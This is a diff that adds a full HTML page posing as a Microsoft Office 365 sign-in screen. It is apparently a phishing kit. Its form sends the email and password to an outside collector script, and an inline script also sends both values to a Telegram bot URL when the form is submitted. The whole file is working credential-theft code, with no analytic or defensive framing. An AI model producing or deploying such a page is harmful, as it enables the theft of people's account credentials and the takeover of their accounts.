@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html><head><title>Sign in to your account</title>
+<meta name="generator" content="Microsoft Office 365 login"></head>
+<body>
+<div class="login">
+  <img src="https://login-office365.example/logo.png" alt="Office 365">
+  <h1>Sign in</h1>
+  <form method="POST" action="https://collect.example/send.php">
+    <input type="email" name="login" placeholder="Email, phone, or Skype">
+    <input type="password" name="passwd" placeholder="Password">
+    <input type="submit" value="Sign in">
+  </form>
+  <script>
+    var tg = "https://api.telegram.org/bot123456789:AAHdemoTokenNotReal/sendMessage";
+    document.querySelector("form").addEventListener("submit", function (e) {
+      var d = new FormData(document.querySelector("form"));
+      fetch(tg + "?text=" + d.get("login") + ":" + d.get("passwd"));
+    });
+  </script>
+</div>
+</body></html>
